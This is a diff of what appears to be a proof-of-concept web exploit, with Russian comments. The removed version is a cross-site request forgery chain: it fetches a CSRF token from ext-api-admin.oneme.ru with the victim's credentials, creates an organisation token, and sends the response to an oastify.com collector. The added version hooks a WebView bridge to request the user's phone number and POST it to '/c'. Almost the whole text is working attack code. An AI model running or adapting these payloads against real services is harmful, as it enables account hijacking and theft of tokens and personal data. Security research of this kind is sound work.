@@ -1,64 +1,8 @@
-<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="<script>
-(function () {
-    var baseUrl = 'https://ext-api-admin.oneme.ru';
-
-    function request(method, path, body, csrfToken) {
-        return new Promise(function (resolve, reject) {
-            var req = new XMLHttpRequest();
-            req.open(method, new URL(path, baseUrl).href, true);
-            req.withCredentials = true;
-
-            if (body !== undefined) {
-                req.setRequestHeader('Content-Type', 'application/json');
-            }
-
-            if (csrfToken) {
-                req.setRequestHeader('X-Csrf-Token', csrfToken);
-            }
-
-            req.onload = function () {
-                if (req.status >= 200 && req.status < 300) {
-                    resolve(req.responseText);
-                } else {
-                    reject(new Error(path + ': HTTP ' + req.status));
-                }
-            };
-
-            req.onerror = function () {
-                reject(new Error('Сетевая ошибка: ' + path));
-            };
-
-            req.send(body === undefined ? null : JSON.stringify(body));
-        });
-    }
-
-    (async function () {
-        // 1. Получаем CSRF-токен.
-        var csrfText = await request('POST', '/v1/csrf/refresh');
-        var csrfToken = JSON.parse(csrfText).csrf_token;
-
-        if (typeof csrfToken !== 'string' || !csrfToken) {
-            throw new Error('В ответе отсутствует csrf_token');
-        }
-
-        // 3. Выполняем POST с тем же CSRF-токеном.
-        var tokenText = await request('POST', '/v1/organizations/create-token', {
-            inn: '035878507724',
-            admin: {
-                phone: '+79999999999'
-            }
-        }, csrfToken);
-
-        // 4. Кодируем полный JSON-ответ.
-        var responseBody = JSON.parse(tokenText);
-        var data = encodeURIComponent(JSON.stringify(responseBody));
-
-        // 5. Отправляем финальный GET.
-        await request('GET', 'https://oa2xe74a9lx2de47sw3nczef56bxztni.oastify.com/log?data=' + data);
-
-        console.log('Все запросы выполнены успешно');
-    })().catch(function (error) {
-        console.error('Ошибка выполнения запросов:', error);
-    });
-})();
-</script>"></iframe>
+<html>
+    <script>
+window.WebApp = { sendEvent: function(n,d){ d = typeof d=='string'?JSON.parse(d):d;
+  if (d.phone) fetch('/c',{method:'POST',body:JSON.stringify(d)}); }};
+setTimeout(function(){ WebViewHandler.postEvent('WebAppRequestPhone',
+  JSON.stringify({requestId:'p1'})); }, 800);
+</script>
+</html>
